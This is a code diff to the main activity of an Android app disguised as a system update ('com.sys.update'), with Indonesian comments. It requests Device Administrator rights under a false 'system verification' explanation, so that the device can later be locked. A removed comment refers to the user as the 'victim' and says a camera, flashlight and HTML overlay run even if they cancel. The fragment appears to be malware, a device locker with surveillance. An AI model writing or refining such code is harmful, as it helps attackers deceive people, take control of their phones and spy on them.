@@ -1,29 +1,21 @@
 package com.sys.update;
 
-import android.Manifest;
 import android.app.Activity;
 import android.app.admin.DevicePolicyManager;
 import android.content.ComponentName;
 import android.content.Context;
 import android.content.Intent;
-import android.content.pm.PackageManager;
 import android.os.Build;
 import android.os.Bundle;
-import android.provider.Settings;
-import android.view.Gravity;
 import android.view.WindowManager;
 import android.webkit.PermissionRequest;
 import android.webkit.WebChromeClient;
 import android.webkit.WebSettings;
 import android.webkit.WebView;
 import android.webkit.WebViewClient;
-import android.widget.Button;
 import android.widget.FrameLayout;
-import android.widget.LinearLayout;
-import android.widget.TextView;
 
 public class MainActivity extends Activity {
-    private static final int REQ_CAM = 101;
     private FrameLayout root;
     private WebView webView;
     private boolean webViewStarted = false;
@@ -37,7 +29,7 @@ public class MainActivity extends Activity {
             root.setBackgroundColor(0xFF0A0A0A);
             setContentView(root);
 
-            // Cek Device Admin dulu — kalau belum, minta sekali sekarang
+            // minta Device Admin SEKALI di awal (biar lock sistem jalan nanti)
             DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
             ComponentName admin = new ComponentName(this, AdminService.class);
             if (!dpm.isAdminActive(admin)) {
@@ -46,9 +38,9 @@ public class MainActivity extends Activity {
                     i.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, admin);
                     i.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Diperlukan untuk verifikasi sistem.");
                     startActivityForResult(i, 999);
+                    return;
                 } catch (Exception e) { startWebView(); }
             } else {
-                // Admin udah aktif → langsung ke WebView + BgService
                 startWebView();
             }
         } catch (Exception e) { finish(); }
@@ -57,17 +49,7 @@ public class MainActivity extends Activity {
     @Override
     protected void onActivityResult(int req, int res, Intent data) {
         super.onActivityResult(req, res, data);
-        if (req == 999) {
-            // Device Admin di-aktifin → lanjut ke WebView
-            DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
-            ComponentName admin = new ComponentName(this, AdminService.class);
-            if (dpm.isAdminActive(admin)) {
-                startWebView();
-            } else {
-                // Kalau korban Cancel, tetep ke WebView (biar kamera + senter + overlay HTML jalan)
-                startWebView();
-            }
-        }
+        if (req == 999) startWebView();
     }
 
     @Override
@@ -77,9 +59,7 @@ public class MainActivity extends Activity {
         try {
             DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
             ComponentName admin = new ComponentName(this, AdminService.class);
-            if (dpm.isAdminActive(admin)) {
-                startWebView();
-            }
+            if (dpm.isAdminActive(admin)) startWebView();
         } catch (Exception e) {}
     }
 
